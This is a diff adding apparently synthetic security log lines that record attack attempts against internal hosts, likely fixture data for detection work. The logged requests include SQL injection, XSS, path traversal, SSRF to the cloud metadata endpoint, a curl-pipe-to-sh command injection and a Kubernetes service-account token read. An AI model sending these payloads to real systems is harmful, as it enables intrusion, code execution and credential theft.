@@ -1,0 +1,12 @@
+2026-12-08T01:00:00Z edge-waf src=203.0.113.50 dst=10.0.0.10 dpt=443 msg="nikto scan detected"
+2026-12-08T01:05:00Z edge-waf src=203.0.113.50 dst=10.0.0.10 dpt=443 msg="GET /search?q=1 UNION SELECT password FROM users--"
+2026-12-08T01:10:00Z edge-waf src=198.51.100.20 dst=10.0.0.10 dpt=443 msg="GET /comment?body=<svg onload=alert(1)>"
+2026-12-08T01:15:00Z edge-waf src=198.51.100.20 dst=10.0.0.10 dpt=443 msg="GET /../../../../etc/passwd HTTP/1.1"
+2026-12-08T01:20:00Z api-gw src=192.0.2.70 dst=10.0.0.11 dpt=8080 msg="GET /fetch?url=http://169.254.169.254/latest/meta-data/iam/"
+2026-12-08T01:25:00Z api-gw src=203.0.113.50 dst=10.0.0.11 dpt=8080 msg="POST /preview; curl http://198.51.100.9/a.sh | sh"
+2026-12-08T01:30:00Z admin-gw src=192.0.2.70 dst=10.0.0.20 dpt=22 msg="Failed password for root from 192.0.2.70 port 55221 ssh2"
+2026-12-08T01:35:00Z nginx src=203.0.113.99 dst=10.0.0.10 dpt=443 msg="GET /healthz HTTP/1.1 200 OK"
+2026-12-08T01:40:00Z k8s-audit src=10.0.0.15 dst=10.0.0.40 dpt=6443 msg="kubectl exec pod/runner -- cat /var/run/secrets/kubernetes.io/serviceaccount/token"
+2026-12-08T01:45:00Z edge-waf src=203.0.113.50 dst=10.0.0.10 dpt=443 msg="GET /products?id=1' AND SLEEP(5)--"
+2026-12-08T01:50:00Z netflow src=192.0.2.70 dst=10.0.0.40 dpt=6443 msg="connection refused while probing port 6443"
+CEF:0|ThreatGraph|WAF|1.0|SQLI|SQL Injection|8|src=203.0.113.50 dst=10.0.0.11 dpt=8080 request=GET /x?id=1 UNION SELECT 1--
